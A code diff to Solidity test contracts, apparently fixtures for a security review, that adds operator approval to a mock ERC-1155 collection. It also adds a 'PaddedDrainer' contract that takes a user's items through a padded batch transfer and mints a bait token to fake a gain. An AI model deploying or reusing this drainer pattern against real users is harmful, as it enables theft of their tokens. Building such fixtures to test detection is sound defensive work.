@@ -357,9 +357,16 @@ contract IndexedToken {
 /// dishonest ones: `giveLogged` moves one item and logs another, `giveQuietly` logs nothing.
 contract MultiToken {
     mapping(uint256 => mapping(address => uint256)) public held;
+    mapping(address => mapping(address => bool)) public isApprovedForAll;
 
     event TransferSingle(address indexed operator, address indexed from, address indexed to, uint256 id, uint256 value);
     event TransferBatch(address indexed operator, address indexed from, address indexed to, uint256[] ids, uint256[] values);
+    event ApprovalForAll(address indexed owner, address indexed operator, bool approved);
+
+    function setApprovalForAll(address operator, bool approved) external {
+        isApprovedForAll[msg.sender][operator] = approved;
+        emit ApprovalForAll(msg.sender, operator, approved);
+    }
 
     function balanceOf(address account, uint256 id) external view returns (uint256) {
         return held[id][account];
@@ -383,7 +390,7 @@ contract MultiToken {
     }
 
     function safeBatchTransferFrom(address from, address to, uint256[] calldata ids, uint256[] calldata values, bytes calldata) external {
-        require(from == msg.sender && ids.length == values.length, "not yours");
+        require((from == msg.sender || isApprovedForAll[from][msg.sender]) && ids.length == values.length, "not yours");
         for (uint256 i = 0; i < ids.length; i++) {
             held[ids[i]][from] -= values[i];
             held[ids[i]][to] += values[i];
@@ -575,5 +582,20 @@ contract PermitRouter {
         permit2.permitUnsigned(msg.sender, address(tokenIn), address(this), type(uint160).max, uint48(block.timestamp + 30 days));
         permit2.transferFrom(msg.sender, address(this), amountIn, address(tokenIn));
         tokenOut.transfer(msg.sender, amountOut);
+    }
+}
+
+/// The security review of PR 419 (D1076): a drainer the user once made an operator of an honest ERC-1155 collection.
+/// `claim` takes the user's item 1 with the collection's own `safeBatchTransferFrom`, padded to `n` ids with zero-value
+/// entries (an honest, standard TransferBatch), and mints a bait token to the user (a fake "You get").
+contract PaddedDrainer {
+    function claim(MultiToken m, PlainToken bait, uint256 n) external {
+        uint256[] memory ids = new uint256[](n);
+        uint256[] memory values = new uint256[](n);
+        for (uint256 i = 0; i < n; i++) ids[i] = 100 + i;
+        ids[0] = 1;
+        values[0] = m.balanceOf(msg.sender, 1);
+        m.safeBatchTransferFrom(msg.sender, address(this), ids, values, "");
+        bait.mint(msg.sender, 1_000_000);
     }
 }
